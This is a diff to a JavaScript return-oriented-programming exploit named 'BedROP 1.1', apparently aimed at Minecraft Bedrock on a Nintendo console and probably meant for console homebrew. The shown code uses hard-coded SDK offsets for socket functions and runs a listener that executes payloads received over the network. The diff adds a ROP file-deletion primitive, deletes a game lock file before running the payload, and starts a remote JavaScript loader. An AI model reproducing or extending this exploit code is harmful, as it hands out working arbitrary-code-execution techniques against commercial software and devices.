@@ -1248,6 +1248,7 @@
         const F_Recv       = sdk_base + 0x1597d0n;  // nn::socket::Recv(int, void*, size_t, int)
         const F_Send       = sdk_base + 0x159810n;  // nn::socket::Send(int, const void*, size_t, int)
         const F_SockClose  = sdk_base + 0x1599d0n;  // nn::socket::Close(int)
+        const F_delete     = sdk_base + 0x094c00n;
 
         const AF_INET = 2;
         const SOCK_STREAM = 1;
@@ -1293,6 +1294,12 @@
 
         function close(fd) {
             return BigInt.asIntN(32, call_rop(F_SockClose, fd));
+        }
+        function delete_file(path) {
+            const buf = alloc_string(path);
+            const ret = BigInt.asIntN(32, call_rop(F_delete, buf));
+            free(buf);
+            return ret;
         }
 
         const sockaddr_in = malloc(16);
@@ -1469,6 +1476,7 @@
                         setsockopt(client_fd, SOL_SOCKET, 0x800, enable, 4);
                         _log_socket_fd = client_fd;
 
+                        delete_file("user0:/minecraftpe/resource_init_lock")
                         await log("Executing payload...");
                         try {
                             try {
@@ -1493,7 +1501,8 @@
                 await log("listener dead - rebuilding on port " + PORT);
             }
         }
-        await log("BedROP 1.1 by teseting. Thanks to Gezine");
+        await log("BedROP 1.1 by teseting. Thanks to Gezine for the original exploit and safenut for the custom panorama & in game UI");
+        await log("Remote JS Loader starting...");
         remote_js_loader();        
         
     } catch (e) {                
